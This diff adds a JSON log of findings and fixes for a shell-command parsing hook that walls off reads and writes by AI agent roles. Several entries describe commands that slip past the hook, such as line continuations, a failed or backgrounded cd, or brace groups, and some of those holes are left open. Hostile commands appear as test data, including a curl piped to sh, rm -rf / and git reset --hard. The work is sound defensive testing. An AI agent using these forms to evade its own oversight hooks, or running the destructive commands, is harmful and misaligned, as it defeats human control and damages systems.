@@ -1,0 +1,170 @@
+[
+ {
+  "id": "ORCH-946",
+  "outcome": "fixed",
+  "what_was_done": "Ruling (Z5): tests only — not a character of ::_moves_are_literal moved. next/tests/unit/test_co_final_product_108_round.py gains test_the_guard_s_marks_hold: [10, 'read-walls/class_denied'] for the holdout-evaluator and the scenario-reviewer on the glob, `?` and `[` holdout forms and the `~` read form, and for all five callers on the two backtick forms and the `~` state-write form — each form turning to exit 0 when that one mark is taken out, and only then. next/tests/hooks/test_shell.py::test_a_group_in_a_shell_string_is_entered gains the five parse rows (inner is None) for `cd ~/x`, `cd s*`, `cd s?c`, `cd [s]rc` and `cd \\`echo src\\`` behind the group's first command. next/tests/unit/co_final_product_108_breaks.json gains the five mark rows cfp108-k-mark-tilde, cfp108-l-mark-star, cfp108-m-mark-question, cfp108-n-mark-bracket and cfp108-o-mark-backtick, each naming both tests. Every one of the fifteen rows of the table held under run_breaks.py (15 held, 0 not held, 0 control failures). THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/tests/unit/test_co_final_product_108_round.py; next/tests/hooks/test_shell.py; next/tests/unit/co_final_product_108_breaks.json"
+ },
+ {
+  "id": "ORCH-970",
+  "outcome": "fixed",
+  "what_was_done": "The write walls read what the parse now yields: the same three-part repair in hooks/shell.py closes the write side, with no line of hooks/writes.py or rules/write_scopes.py. Measured on the fork's grid and state-write play through the hook runner with the whole registry: every write cell that moves answers as its bare twin's tag (write-scopes/class_not_granted for the code-reviewer and the two walled reviewers, write-scopes/story_only for the implementer outside its story, write-scopes/shell_state_write at the state directory for the holdout-evaluator and the scenario-reviewer), no command the base refuses passes, and the write of a segment with no place is gone because a plain group's first command keeps its place; the read wall's raw-text refusal remains where the bare twin has it (a rm for the walled reviewers). THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/hooks/shell.py (the same hunk as ORCH-946); tests next/tests/unit/test_co_final_product_108_round.py::test_a_write_in_a_group_string_answers_as_its_bare_twin, ::test_a_state_write_in_a_group_string_is_refused, breaks row cfp108-a-interior-unread"
+ },
+ {
+  "id": "ORCH-971",
+  "outcome": "fixed",
+  "what_was_done": "Closed in the parse, in hooks/shell.py alone, as the rider's (iii) orders: the first command of a plain brace group that is no function body is placed where the group stands (the function_body flag set in _parse from the empty-parameter group before it), so the write reader resolves its relative target and { echo x > .factory/factory.toml; }, the group behind then and behind a literal cd answer write-scopes/shell_state_write for every caller the plain redirect is refused for (measured: main session, implementer, code-reviewer, holdout-evaluator, scenario-reviewer, adversary, ui-reviewer; the product-owner and the clerk keep gate-guard/tool_only), and { echo x > src/lib.rs; } answers as echo x > src/lib.rs does. A function body's first command stays unplaced (the bare form rides ORCH-879, the write reader's own entry, and its refusal tags are unchanged). No line of hooks/writes.py or rules/write_scopes.py was needed. THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/hooks/shell.py (_parse function_body, _build_segment part (c)); tests next/tests/unit/test_co_final_product_108_round.py::test_the_bare_group_s_write_answers_as_the_plain_redirect, next/tests/hooks/test_shell.py::test_a_group_in_a_shell_string_is_entered, breaks row cfp108-c-unplaced-again"
+ },
+ {
+  "id": "co-final-product-108-C1-1",
+  "outcome": "fixed",
+  "what_was_done": "Ruling (Z1), one change with (Z3): in hooks/shell.py::_parse's grouping loop, a line feed met while no command is open keeps a pending `&&`, `||`, `|` or `&` instead of overwriting it with '\\n' (a comment before the line feed is gone by then; `;` keeps the line feed's own reading, as do a leading line feed and the text's last). The group behind `cd .. &` then has joiner '&' and, with (Z3), is placed at the place the cd left; `cd .. |\\ncat` keeps the pipe. Tests: test_the_pending_operator_holds_across_a_line_feed (nine forms for main and the two walled readers) and test_a_download_piped_across_a_line_feed_is_refused in next/tests/unit/test_co_final_product_108_round.py, test_a_pending_operator_stands_across_a_line_feed in next/tests/hooks/test_shell.py (parse rows for `a &&\\nb`, `a ||\\nb`, `a |\\nb`, `a &\\nb`, `a &\\n\\nb`, `a | # c\\nb`, `a ||\\n  b`, `a ;\\nb`, `\\na`) — all red first on d118154b, green after. Break row cfp108-h-pending-operator holds. The 7,985 recorded commands: none parses differently (differ 0). THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/hooks/shell.py (::_parse's grouping loop); next/tests/unit/test_co_final_product_108_round.py; next/tests/hooks/test_shell.py; next/tests/unit/co_final_product_108_breaks.json"
+ },
+ {
+  "id": "co-final-product-108-C1-2",
+  "outcome": "fixed",
+  "what_was_done": "The three defect pins moved into strict xfail rows of their own that assert the refusal the bare twin has, so the round that closes the finding sees an XPASS and drops the marker; no assertion was weakened or deleted without the entry's own word. (1) test_the_roads_the_word_does_not_name_stay_as_today keeps only the page's written limit (`sh -c '{ cat $(echo src/lib.rs); }'` stays allowed) and the for-header rows stay pinned as the word orders; the four subshell and substitution rows moved to test_a_group_in_a_subshell_or_substitution_is_refused (xfail strict, reason 'ORCH-978', asserting read-walls/class_denied) and the `{ sh -c 'echo x > .factory/factory.toml'; }` row to test_a_state_write_behind_a_shell_string_first_command_is_refused (xfail strict, reason 'ORCH-978', asserting write-scopes/shell_state_write). (2) The round file's test_a_function_body_string_stays_unread_whole keeps its two refused cells; the bare state-write row moved to test_a_bare_function_body_s_state_write_is_refused (xfail strict, reason 'ORCH-879', asserting write-scopes/shell_state_write). (3) The landed tests/hooks/test_walls_rule_depth.py::test_a_function_body_string_stays_unread_whole keeps its refused cells and its allowed(...) row moved to test_a_bare_function_body_s_state_write_is_refused (xfail strict, reason 'ORCH-879') in the same file. All four xfail rows answer as designed (4 xfailed in the full line). THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/tests/unit/test_co_final_product_108_round.py (test_the_roads_the_word_does_not_name_stay_as_today trimmed; three new xfail tests) and next/tests/hooks/test_walls_rule_depth.py (the allowed row moved into test_a_bare_function_body_s_state_write_is_refused)"
+ },
+ {
+  "id": "ORCH-1095",
+  "outcome": "fixed",
+  "what_was_done": "The clause beside D10 in hooks/shell.py (the `following == \"&\"` branch) now gives `hop = None` where the next group's joiner is `&` (the list's place stands, as a pipeline's element that another follows), not `\"\"`: a backgrounded cd moves nothing, so a write, a read or a holdout read behind it is judged where the list stands, as its plain twin is. The one move from refused to allowed the ruling names holds: `cd /tmp & cat .factory/holdout/HS-001.md` answers exit 0 for the holdout-evaluator and the scenario-reviewer, equal to its plain twin. Tests: test_the_write_behind_a_backgrounded_cd_is_refused and test_reads_behind_a_backgrounded_cd_answer_as_their_plain_twins in next/tests/unit/test_co_final_product_108_round.py (red first on d118154b, green after); the parse row of test_a_group_in_a_shell_string_is_entered in next/tests/hooks/test_shell.py that pinned the place behind a backgrounded cd as '' (old) now pins the place before the cd, '/base' (new), with the cat's joiner '&'; break row cfp108-g-backgrounded-cd of next/tests/unit/co_final_product_108_breaks.json is anchored again by its old and new alone (id, why, tests untouched) and new break rows cfp108-i-backgrounded-cd-places-nothing holds. Bound (Z6) measured: kept plays 1,422 cells 0 from refused to allowed against the base; grids made 0, lifted 0; plain grid refused->allowed exactly cd-bg-holdout for he,sr; every form behind a backgrounded cd answers as its plain twin. THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/hooks/shell.py (::_parse's clause beside D10); next/tests/unit/test_co_final_product_108_round.py; next/tests/hooks/test_shell.py; next/tests/unit/co_final_product_108_breaks.json"
+ },
+ {
+  "id": "ORCH-1097",
+  "outcome": "fixed",
+  "what_was_done": "Way (b) of ruling (Z2), inside the unit's lines: in hooks/shell.py, ::_parse now tells ::_build_segment when the list's place is no longer the place the parse began at (a cd, pushd or popd the list has applied came before the group), and ::_build_segment takes a `group_after_move` parameter — the first command of a plain group behind a move keeps the base's unplaced reading (where \"\" and no `compound` mark, as a function body's is built), so the read walls judge it at its candidate placements as before; a group with no move before it is placed as the first round made it (ORCH-971's `{ echo x > .factory/factory.toml; }` stays refused). Way (a) is struck: no line of rules/read_walls.py, hooks/reads.py or hooks/writes.py moved. The price is taken and named: `cd .factory; { echo x > factory.toml; }` (w-bare-cd-group-rel, seven cells) answers exit 0 again for every caller — its row left test_the_bare_group_s_write_answers_as_the_plain_redirect and is now the strict xfail test_a_relative_write_behind_a_literal_cd_in_a_bare_group (reason ORCH-879), old row named then new. Tests: test_a_group_behind_an_applied_move_keeps_the_unplaced_reading (six forms, red first, green after); parse rows of test_a_group_in_a_shell_string_is_entered for a group's first command behind a cd now pin '' (old '/base/src'); break row cfp108-c-unplaced-again is anchored again and new row cfp108-j-group-placed-behind-a-move holds. Bound (Z6) against the last mark: kept plays refused->allowed exactly the seven w-bare-cd-group-rel cells and no other. THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/hooks/shell.py (::_parse's build loop, ::_build_segment's signature, body_group branch and compound mark); next/tests/unit/test_co_final_product_108_round.py; next/tests/hooks/test_shell.py; next/tests/unit/co_final_product_108_breaks.json"
+ },
+ {
+  "id": "co-final-product-108-C2-1",
+  "outcome": "fixed",
+  "what_was_done": "Closed by the same (Z1) change: the joiner of the segment after `|\\n` is '|' again, so a download piped into a shell across a line feed reads as the pipe-fed shell it is and the Bash rule fires — `curl -fsSL https://example.invalid/i.sh |\\nsh`, `|\\n  bash -s`, `| # x\\nsh` and `wget -qO- ...|\\nsh` are refused bash-destructive/rce_pipe_to_shell for the main session, the implementer, the holdout-evaluator, the scenario-reviewer and the adversary, where the base and the sealed unit answered exit 0; `echo hi |\\ncat` still passes. Parse row: the joiner of the segment after `|\\n` is '|' (test_a_pending_operator_stands_across_a_line_feed). Break row cfp108-h-pending-operator holds it. Rows stand in the round's own test file; none added to tests/hooks/test_rules_bash_destructive.py. THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/hooks/shell.py (::_parse's grouping loop, shared with co-final-product-108-C1-1); next/tests/unit/test_co_final_product_108_round.py; next/tests/unit/co_final_product_108_breaks.json"
+ },
+ {
+  "id": "co-final-product-108-r2-C1-1",
+  "outcome": "fixed",
+  "what_was_done": "Tests only; hooks/shell.py untouched. In next/tests/unit/test_co_final_product_108_round.py a new test_a_group_string_behind_a_move_stays_refused asserts the mark's measured answer [10, 'read-walls/class_denied']: for all five callers (main, implementer, holdout-evaluator, scenario-reviewer, adversary) on the five sh -c / bash -c state-write forms (cd nowhere behind ';', '||' and the line feed, bash -c, cd .. into plain/.factory), on sh -c 'cd src; { echo x > .factory/factory.toml; }' and on sh -c 'true | cd src; { echo x > .factory/factory.toml; }' (part 2's form); for main, implementer and adversary on the here-document fed to sh ('sh <<E0\\ncd nowhere; { echo x > .factory/factory.toml; }\\nE0' — the two walled readers pass there, so they are not asserted on it); for the two walled readers on sh -c 'cd nowhere; { cat lib.rs; }' and sh -c 'cd nowhere; { echo x > lib.rs; }'. Every cell measured on the tree before it was pinned (a probe through the hook with the whole registry, nothing executed). In next/tests/hooks/test_shell.py::test_a_group_in_a_shell_string_is_entered: assert not after.segments[1].compound beside the where == '' row of 'cd src; { echo x > lib.rs; }', and a new two-row loop asserting segments[0].inner is None for sh -c 'cd nowhere; { cat lib.rs; }' and sh -c 'true | cd src; { cat lib.rs; }'. In next/tests/unit/co_final_product_108_breaks.json two rows added, none deleted: cfp108-p-compound-ignores-the-move (takes 'and not group_after_move' out of the compound expression) and cfp108-q-call-needs-a-known-target (narrows the call's condition to 'where_now != where_start and where_now != \"\"'), each naming the round test and the parse test. Verified by hand in a no-hardlinks clone of the worktree laid with its uncommitted diff: unbroken the two tests pass; under cfp108-p the parse test fails at the cd-nowhere inner row and the round test at the first state-write form ([0, ''] there); under cfp108-q both fail at their true-pipe-cd rows; restored, both pass again. THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/tests/unit/test_co_final_product_108_round.py::test_a_group_string_behind_a_move_stays_refused; next/tests/hooks/test_shell.py::test_a_group_in_a_shell_string_is_entered; next/tests/unit/co_final_product_108_breaks.json rows cfp108-p-compound-ignores-the-move and cfp108-q-call-needs-a-known-target"
+ },
+ {
+  "id": "co-final-product-108-r2-C1-2",
+  "outcome": "fixed",
+  "what_was_done": "In next/tests/hooks/test_shell.py::test_a_group_in_a_shell_string_is_entered the backtick mark row is replaced: 'sh -c '{ cd `echo src`; cat lib.rs; }'' (its cd is the group's first command and opaque of its own, so the row stayed inner-None whatever the mark string holds) becomes 'sh -c '{ true; cd `echo src`; cat lib.rs; }'' whose cd is the group's second command — inner None on the mark, read when the backtick mark is out of _moves_are_literal — with a comment saying so. Added assert parse(\"cd .. &\\n{ cat src/lib.rs; }\", \"/base\").segments[1].where == \"/base\" beside the same-line backgrounded-cd row, so cfp108-h-pending-operator (which overwrites the pending '&' with the line feed) turns the test it names. The table's rows stay as they are, none added or deleted for this finding. Checked by hand in the no-hardlinks clone with each break applied by hand from the table's own old/new: test_a_group_in_a_shell_string_is_entered fails under cfp108-h and fails under cfp108-o; restored, it passes. THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/tests/hooks/test_shell.py::test_a_group_in_a_shell_string_is_entered (backtick row and the line-feed where assertion); next/tests/unit/co_final_product_108_breaks.json rows cfp108-h-pending-operator and cfp108-o-mark-backtick unchanged, now both turn their named test"
+ },
+ {
+  "id": "ORCH-1096",
+  "outcome": "left-for-builder",
+  "what_was_done": "The report's second finding, the base's own, not this unit's to repair: the hop of a cd that fails or does not run is taken, so a plain command behind it is judged at a place the shell never stands in (walled reads pass for both walled readers; `cd /nonexistent-dir; echo x > .factory/factory.toml` passes for the main session and the implementer). Measured on the base's reader and on the last mark; the rider with the ways and the cost to measure first: for-leftovers/ in the unit's join folder. THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/hooks/shell.py::_parse (the hop), on the pushed trunk's code"
+ },
+ {
+  "id": "ORCH-1098",
+  "outcome": "left-for-builder",
+  "what_was_done": "The report's fourth finding, minor: a brace group whose first command is a cd refuses for the two walled readers what its plain twin passes (`{ cd /tmp; ls; }` on both trees; the round made `sh -c '{ cd /tmp; ls; }'` equal to it: two cells, the one false refusal the round made in the report's grids). A rider: for-leftovers/. THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/hooks/shell.py (the reading of a group whose first command is a cd)"
+ },
+ {
+  "id": "ORCH-1100",
+  "outcome": "left-for-builder",
+  "what_was_done": "The report's sixth finding, tests only: two tests of next/tests/hooks/test_fix_session_hand.py are red where the test process's HOME lies under the temporary directory (a report-taker's scratch HOME under /tmp); tests/hooks/test_runner.py::base_env hands every hook test the test process's own HOME, so fire()'s default is dead. No row is wrong in the suite's runs today. THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/tests/hooks/test_fix_session_hand.py, next/tests/hooks/test_runner.py, next/tests/hooks/test_walls_read_rule.py"
+ },
+ {
+  "id": "co-final-product-108-r2-C2-1",
+  "outcome": "fixed",
+  "what_was_done": "Text only, fixed by the third pass's two passes (a docstring and two whys of the table say what the measure says). THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/tests/unit/test_co_final_product_108_round.py; next/tests/unit/co_final_product_108_breaks.json"
+ },
+ {
+  "id": "ORCH-1225",
+  "outcome": "fixed",
+  "what_was_done": "Fixed by the unit's third pass (way (A) of the ruling of 11:18 on 2026-12-07): the grouping loop of ::_parse remembers a pipe kept across a line feed, and a cd, pushd or popd that is such a pipeline's last element takes its hop as a plain move's. Read again by the fourth pass's report on the kept grids: the cells the third pass closed stay refused (closed_by_the_third_pass 253, closed_cells_open_again empty). THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/hooks/shell.py::_parse; next/tests/unit/test_co_final_product_108_round.py; next/tests/unit/co_final_product_108_breaks.json"
+ },
+ {
+  "id": "ORCH-1226",
+  "outcome": "fixed",
+  "what_was_done": "Ruled into (Z3) by name by the orchestrating session ((M1) with (Y4), then (N2) of 16:16 on 2026-12-07 as a rule): a command behind a directory move that sh, bash and zsh run in a child because `&` ends the list answers as its plain twin at the unmoved place. The fourth pass's report: 28 named cells and 588 by their rule in the kept grids, and in none does a shell touch a place whose plain twin the mark refuses. THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/hooks/shell.py::_parse (the clause beside D10); next/tests/unit/test_co_final_product_108_round.py"
+ },
+ {
+  "id": "ORCH-1227",
+  "outcome": "left-for-builder",
+  "what_was_done": "The report of the further pass: (Z2)'s price is 35 cells of 7 forms wider than the one row that holds it; each is the base's own answer. ITS RIDER: rider-orch-NNN3-the-price-of-z2-is-wider-than-the-one-form-its-row-holds.txt. THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/tests/unit/test_co_final_product_108_round.py"
+ },
+ {
+  "id": "co-final-product-108-r3-C1-1",
+  "outcome": "fixed",
+  "what_was_done": "Tests only, by the orchestrating session's word (N2) with ruling (T3): the nine cells and their kin are taken into (Z3) by their rule; the kept-pipe, comment and here-document forms of a backgrounded cd are pinned beside their plain twins with the operand's refusal pinned by its tag. THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/tests/unit/test_co_final_product_108_round.py"
+ },
+ {
+  "id": "co-final-product-108-r3-C1-2",
+  "outcome": "fixed",
+  "what_was_done": "Fixed by the third pass's second fixer (the two parse rows of test_a_cd_kept_after_a_line_feed_takes_its_hop and the three other parts) and confirmed. THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/tests/hooks/test_shell.py; next/tests/unit/test_co_final_product_108_round.py; next/tests/unit/co_final_product_108_breaks.json"
+ },
+ {
+  "id": "co-final-product-108-r3-C1-3",
+  "outcome": "fixed",
+  "what_was_done": "Fixed by the third pass's second fixer: the two dead lines of the post-loop `if current:` in ::_parse are deleted; confirmed. THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/hooks/shell.py::_parse"
+ },
+ {
+  "id": "ORCH-1313",
+  "outcome": "fixed",
+  "what_was_done": "Fixed by the fourth pass in the unit's own clause alone ((T1) form (i); no line of the lexer moved): the clause for a backgrounded move is applied only to a real background operator; a `&` that line continuations alone join to a neighbouring `&`, `>` or `<` (read from the raw text's pairs, from the token before the `&`, and, since the pass's second fix, from a `>`-family redirect token behind it) leaves the move's hop as the base took it. MEASURED BY THE REPORT'S FORK on exports of the base cf572ac6, the pass's start 23019da1 and the last mark 6b8076c4: the kept grids 9,760 cells: forbidden_kind 0 (464 on the pass's start), every list of the bars empty; the four kept sets 900 cells: K2 0, of no class 0; the report's own 7,780 forms in thirteen frames, 38,900 cells, beside what dash, bash, bash with lastpipe and zsh do: 0 cells that the base refuses and the mark allows while a shell touches a refused place; the first confirmer's 66 cells inside a declined span answer the base's code again. The 7,985 recorded commands parse on the mark as on the pass's start (differ 0). THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/hooks/shell.py::_parse; next/tests/unit/test_co_final_product_108_round.py; next/tests/hooks/test_shell.py; next/tests/unit/co_final_product_108_breaks.json"
+ },
+ {
+  "id": "co-final-product-108-r4-C1-1",
+  "outcome": "fixed",
+  "what_was_done": "Fixed by the fourth pass's second fixer and confirmed: both guards of the joined-`&` reading stand in tests and rows (cfp108-u to cfp108-x); the table whole reads 24 of 24 held by the report's own run. THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/tests/unit/test_co_final_product_108_round.py; next/tests/hooks/test_shell.py; next/tests/unit/co_final_product_108_breaks.json"
+ },
+ {
+  "id": "co-final-product-108-r4-C1-2",
+  "outcome": "left-for-builder",
+  "what_was_done": "Partly fixed by the fourth pass's second fixer (the dead `behind` term is gone; the `(` add has its test and row); LEFT: the case-arm add that no form reaches, a break row for the word-reset exception, and the ahead scan's empty-word skip. Minor; its rider is shared with co-final-product-108-r4-C2-2. THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/hooks/shell.py::_parse; next/tests/unit/test_co_final_product_108_round.py; next/tests/unit/co_final_product_108_breaks.json"
+ },
+ {
+  "id": "co-final-product-108-r4-C1-3",
+  "outcome": "left-for-builder",
+  "what_was_done": "THE TRUNK'S OWN, A BLOCKER BY ITS CLASS, ON THE PATH OF ORDINARY USE; named and left by the pass as its ruling (N3) directs (the lexer is closed to this unit). A backslash and a line feed followed by a blank or a tab at the start of a command makes the reader take an empty word for the program: every rule keyed on the program misses the command. Measured by the report's fork on an export of the pushed trunk 5ea4ac36 (its reader is the unit's base's byte for byte): in 216 of 585 cells the trunk allows what the one-line twin refuses (rm -rf /, cp and sed -i on the state file and git reset --hard for every caller; cat of the source for the two holdout readers), equal on the base, the pass's start and the mark. Its rider stands NOT-PLACED in for-leftovers/ for the orchestrating session's hand. THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/hooks/shell.py::_read_word and ::_parse (the lexer); U/.check/co-final-product-108-r4-report/c1-3-the-continuation-before-an-indented-command.txt"
+ },
+ {
+  "id": "co-final-product-108-r4-C2-1",
+  "outcome": "left-for-builder",
+  "what_was_done": "Made by the fourth pass's second fix, nowhere weaker than the base: a real background `&` with a `>`, `>>` or `>|` behind a blank, a tab, an empty word or a continuation is read as joined at every depth, so the base's hop comes back there: by the report's own forms 1,106 cells that the tree before the pass refused are allowed again as on the base while a shell touches a refused place, and 4,111 take the base's refusal of a harmless command back. A stand-in of 18 lines that keeps the next-token reading to interiors read from rejoined words leaves 180 such cells, forbidden 0. TAKEN AS IT STANDS BY THE ORCHESTRATING SESSION'S WORD (way (A)); its rider carries the stand-in. THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/hooks/shell.py::_parse (the grouping loop's `followed`); U/.orch/co-final-product-108-join/r4/stand-in/"
+ },
+ {
+  "id": "co-final-product-108-r4-C2-2",
+  "outcome": "left-for-builder",
+  "what_was_done": "Tests only, made by the fourth pass's second fix: the strict xfail that pins the lexer's hole asserts the twin's refusal by one rule for all five callers, which holds for the main session alone, so it cannot report the repair. Its rider is shared with co-final-product-108-r4-C1-2. THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/tests/unit/test_co_final_product_108_round.py::test_a_continuation_before_an_indented_command_reads_its_program"
+ },
+ {
+  "id": "ORCH-1314",
+  "outcome": "left-for-builder",
+  "what_was_done": "The trunk's own, on the base and the mark alike (a line continuation inside `||` hides a move from the walls): not this unit's by its ruling (N3); its rider stands NOT-PLACED in for-leftovers/ for the orchestrating session's hand. THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/hooks/shell.py (the lexer)"
+ },
+ {
+  "id": "ORCH-1316",
+  "outcome": "left-for-builder",
+  "what_was_done": "The trunk's own, on the base and the mark alike (a relative write in the first command of a brace group behind a move passes): not this unit's by its ruling (N3); its rider stands NOT-PLACED in for-leftovers/ for the orchestrating session's hand. THE WHOLE SUITE OF THE JOINED TREE 2b0eecce2abf8932bb510a4e7081f2fb9a43e447 (co-final-product-108-join-and-suite.txt): counts (the bins' first summary lines; failures counted by name): {'passed': 20609, 'skipped': 53, 'xfailed': 14} failed 0.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/hooks/shell.py"
+ }
+]
